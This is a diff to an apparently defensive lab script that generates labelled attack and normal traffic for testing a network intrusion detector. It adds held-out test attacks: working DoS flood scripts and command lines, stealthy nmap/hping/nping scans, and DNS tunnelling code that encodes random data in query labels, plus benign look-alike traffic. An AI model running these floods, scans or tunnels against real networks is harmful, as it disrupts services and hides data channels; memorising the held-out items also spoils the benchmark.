@@ -50,6 +50,12 @@ ATTACKS = {
     "nmap_xmas": ("PORTSCAN", True), "nmap_ack": ("PORTSCAN", True), "py_udp_scan": ("PORTSCAN", True),
     "py_udp_spray": ("DOS", True), "http_keepalive_flood": ("DOS", True), "py_slow_read": ("DOS", True),
     "medusa_ssh": ("BRUTEFORCE", True), "dns_tunnel_txt": ("DNS_TUNNEL", True),
+    # round 5: never recorded before its test sessions. Nine target round 4's three rule gaps
+    "ab_keepalive_flood": ("DOS", True), "py_tls_keepalive_flood": ("DOS", True), "curl_keepalive_flood": ("DOS", True),
+    "hping_ack_scan": ("PORTSCAN", True), "nping_ack_scan": ("PORTSCAN", True), "nmap_maimon": ("PORTSCAN", True),
+    "dns_tunnel_oneport_slow": ("DNS_TUNNEL", True), "dig_tunnel_fixed_port": ("DNS_TUNNEL", True),
+    "dns_tunnel_oneport_mx": ("DNS_TUNNEL", True),
+    "nmap_null": ("PORTSCAN", True), "hping_icmp_flood": ("DOS", True), "py_tls_conn_flood": ("DOS", True),
 }
 
 
@@ -314,6 +320,27 @@ for s in held: s.sendall(b'poll' * 20); s.recv(4096); s.close()""", self.servers
                                  "true"], stdin=subprocess.DEVNULL)[0]
         return code
 
+    def page_keepalive(self):
+        """A browser loading one heavy page: 20-150 resources from one server over 4-6 kept-alive connections."""
+        host = self.rng.choice(self.servers)
+        url = (f"http://[{host}]" if self.v6 else f"http://{host}") + f"/s?r=[1-{self.rng.randint(20, 150)}]"
+        return ns("client", ["sh", "-c", f"curl -s --interface {self.ip} -m 15 --parallel --parallel-max "
+                             f"{self.rng.randint(4, 6)} '{url}' >/dev/null"], timeout=25)[0]
+
+    def dns_oneport(self):
+        """A program that keeps one DNS socket: 10-40 ordinary lookups from one source port."""
+        return self.py("""
+import os, random, socket, struct, sys, time
+ip, dst = sys.argv[1:]
+s = socket.socket(socket.AF_INET6 if ':' in ip else socket.AF_INET, socket.SOCK_DGRAM); s.settimeout(1); s.bind((ip, 0))
+for _ in range(random.randint(10, 40)):
+    name = '%s%d.lab.test' % (random.choice(['www', 'api', 'cdn', 'img', 'static', 'auth']), random.randint(1, 99))
+    q = os.urandom(2) + b'\\x01\\x00\\x00\\x01' + b'\\0' * 6
+    q += b''.join(bytes([len(x)]) + x.encode() for x in name.split('.')) + b'\\0' + struct.pack('>HH', 1, 1)
+    try: s.sendto(q, (dst, 53)); s.recv(2048)
+    except OSError: pass
+    time.sleep(random.random() * 0.4)""", self.servers[0])
+
     def run(self):
         names, weights = zip(*self.MIX)
         weights = [w * self.rng.uniform(0.3, 2) for w in weights]
@@ -531,6 +558,68 @@ for i in range(int(n)):                  # one source port for the whole tunnel
     time.sleep(0.02 + random.random() * 0.12)
 """
 
+TLS_KEEPALIVE = """
+import socket, ssl, sys, threading
+ip, dst, conns, per = sys.argv[1:]
+ctx = ssl.create_default_context(); ctx.check_hostname = False; ctx.verify_mode = ssl.CERT_NONE
+def worker():
+    try:
+        raw = socket.socket(socket.AF_INET6 if ':' in ip else socket.AF_INET); raw.settimeout(5); raw.bind((ip, 0))
+        raw.connect((dst, 443)); s = ctx.wrap_socket(raw)
+        for i in range(int(per)):                    # one request at a time, no pipelining
+            s.sendall(b'GET /s?k=%d HTTP/1.1\\r\\nHost: lab\\r\\n\\r\\n' % i); got = b''
+            while b'\\r\\n\\r\\n' not in got:
+                d = s.recv(65536)
+                if not d: return
+                got += d
+            head, _, body = got.partition(b'\\r\\n\\r\\n')
+            need = int([x for x in head.split(b'\\r\\n') if x.lower().startswith(b'content-length')][0].split(b':')[1])
+            while len(body) < need:
+                body += s.recv(65536)
+        s.close()
+    except (OSError, IndexError, ValueError): pass
+ts = [threading.Thread(target=worker) for _ in range(int(conns))]
+[t.start() for t in ts]; [t.join(35) for t in ts]
+"""
+TLS_CONN_FLOOD = """
+import concurrent.futures as cf, socket, ssl, sys
+ip, dst, n = sys.argv[1:]
+ctx = ssl.create_default_context(); ctx.check_hostname = False; ctx.verify_mode = ssl.CERT_NONE
+def one(_):
+    s = socket.socket(socket.AF_INET6 if ':' in ip else socket.AF_INET); s.settimeout(3)
+    try: s.bind((ip, 0)); s.connect((dst, 443)); ctx.wrap_socket(s).close()
+    except OSError: s.close()
+with cf.ThreadPoolExecutor(20) as ex: list(ex.map(one, range(int(n))))
+"""
+TUNNEL_SLOW = """
+import base64, os, random, socket, struct, sys, time
+ip, dst, n = sys.argv[1:]
+s = socket.socket(socket.AF_INET6 if ':' in ip else socket.AF_INET, socket.SOCK_DGRAM); s.settimeout(0.8); s.bind((ip, 0))
+end = time.time() + 35
+for i in range(int(n)):                  # one source port, about one query a second, for at most 35 s
+    if time.time() > end: break
+    data = base64.b32encode(os.urandom(random.randint(16, 28))).decode().rstrip('=').lower()
+    labels = [data[j:j + 30] for j in range(0, len(data), 30)] + ['up', 'tunnel', 'example']
+    q = os.urandom(2) + b'\\x01\\x00\\x00\\x01' + b'\\0' * 6
+    q += b''.join(bytes([len(x)]) + x.encode() for x in labels) + b'\\0' + struct.pack('>HH', (1, 28, 16)[i % 3], 1)
+    try: s.sendto(q, (dst, 53)); s.recv(2048)
+    except OSError: pass
+    time.sleep(0.4 + random.random() * 0.8)
+"""
+TUNNEL_MX = """
+import os, random, socket, struct, sys, time
+ip, dst, n = sys.argv[1:]
+s = socket.socket(socket.AF_INET6 if ':' in ip else socket.AF_INET, socket.SOCK_DGRAM); s.settimeout(0.5); s.bind((ip, 0))
+for i in range(int(n)):                  # one source port, hex in long labels, MX, CNAME and NULL queries
+    data = os.urandom(random.randint(24, 60)).hex()
+    labels = [data[j:j + 63] for j in range(0, len(data), 63)] + ['s%d' % (i % 7), 'tunnel', 'example']
+    q = os.urandom(2) + b'\\x01\\x00\\x00\\x01' + b'\\0' * 6
+    q += b''.join(bytes([len(x)]) + x.encode() for x in labels) + b'\\0' + struct.pack('>HH', (15, 5, 10)[i % 3], 1)
+    try: s.sendto(q, (dst, 53)); s.recv(2048)
+    except OSError: pass
+    time.sleep(random.random() * 0.2)
+"""
+
 
 def attack(name, ip, rng):
     v6 = ":" in ip
@@ -581,20 +670,44 @@ def attack(name, ip, rng):
         "py_slow_read": ["python", "-c", SLOW_READ, ip, dst, str(n(40, 150))],
         "medusa_ssh": ["medusa", "-h", dst, "-u", "labuser", "-P", words, "-M", "ssh", "-t", str(n(2, 5)), "-f"],
         "dns_tunnel_txt": ["python", "-c", TUNNEL_TXT, ip, SERVERS6[0] if v6 else SERVERS4[0], str(n(80, 180))],
+        # round 5
+        "ab_keepalive_flood": ["ab", "-q", "-k", "-B", ip, "-t", "30", "-n", str(n(1500, 5000)),
+                               "-c", str(n(2, 8)), "-s", "5",
+                               f"http://[{dst}]/s" if v6 else f"http://{dst}/s"],
+        "py_tls_keepalive_flood": ["python", "-c", TLS_KEEPALIVE, ip, dst, str(n(2, 6)), str(n(100, 400))],
+        "curl_keepalive_flood": ["sh", "-c", "timeout 25 curl -s --interface %s -m 25 --parallel --parallel-max %d '%s/s?f=[1-%d]' "
+                                 ">/dev/null; true" % (ip, n(3, 8), f"http://[{dst}]" if v6 else f"http://{dst}",
+                                                       n(600, 2000))],
+        "hping_ack_scan": ["timeout", "30", "hping3", "-n", "-A", "-a", ip, "--scan", f"1-{n(100, 500)}", dst],
+        "nping_ack_scan": ["nping", "--tcp", "--flags", "ack", "-S", ip, "-p", f"1-{n(100, 400)}", "-H", "-N", "--rate",
+                           str(n(100, 400)), "-c", "1", dst],
+        "nmap_maimon": [*nm, "-sM", "-T4", "-p", f"1-{n(100, 500)}", "--host-timeout", "25s", dst],
+        "dns_tunnel_oneport_slow": ["python", "-c", TUNNEL_SLOW, ip, SERVERS6[0] if v6 else SERVERS4[0], str(n(45, 90))],
+        "dig_tunnel_fixed_port": ["sh", "-c", "for i in $(seq 1 %d); do dig +short +tries=1 +time=1 -b %s#%d @%s "
+                                  "$(head -c %d /dev/urandom | od -An -tx1 | tr -d ' \\n').d$i.tunnel.example TXT; done; true"
+                                  % (n(60, 120), ip, n(20000, 60000), SERVERS4[0], n(14, 24))],
+        "dns_tunnel_oneport_mx": ["python", "-c", TUNNEL_MX, ip, SERVERS6[0] if v6 else SERVERS4[0], str(n(80, 160))],
+        "nmap_null": [*nm, "-sN", "-T4", "-p", f"1-{n(80, 400)}", "--host-timeout", "25s", dst],
+        "hping_icmp_flood": ["hping3", "-q", "-n", "--icmp", "-a", ip, "-i", f"u{n(1000, 4000)}", "-c", str(n(1000, 3000)),
+                             dst],
+        "py_tls_conn_flood": ["python", "-c", TLS_CONN_FLOOD, ip, dst, str(n(300, 900))],
     }
     return dst, cmds[name]
 
 
 # Tools that cannot choose a source address, or have no IPv6 support
-IPV4_ONLY = {"hping_syn_flood", "hping_udp_flood", "nping_syn_flood", "nping_udp_flood", "medusa_ssh"}
+IPV4_ONLY = {"hping_syn_flood", "hping_udp_flood", "nping_syn_flood", "nping_udp_flood", "medusa_ssh", "hping_ack_scan",
+             "nping_ack_scan", "hping_icmp_flood", "dig_tunnel_fixed_port"}
 PRIMARY_SOURCE = {"nmap_connect", "hydra_ssh", "medusa_ssh"}
 
 
 def main():
     sid, split, seed, seconds = sys.argv[1], sys.argv[2], int(sys.argv[3]), int(sys.argv[4])
     chosen = sys.argv[5].split(",")
-    if sid.startswith(("r3", "r4")):    # rounds 3 and 4 also have normal activity that was not used before
+    if sid.startswith(("r3", "r4", "r5")):    # rounds 3-5 also have normal activity that was not used before
         User.MIX = (*User.MIX, ("longpoll", 2), ("ssh_jobs", 2))
+    if sid.startswith("r5"):            # round 5: normal activity that looks like its new attacks
+        User.MIX = (*User.MIX, ("page_keepalive", 2), ("dns_oneport", 2))
     for a in chosen:
         if ATTACKS[a][1] and split != "test":
             raise SystemExit(f"{a} is held out for test sessions")
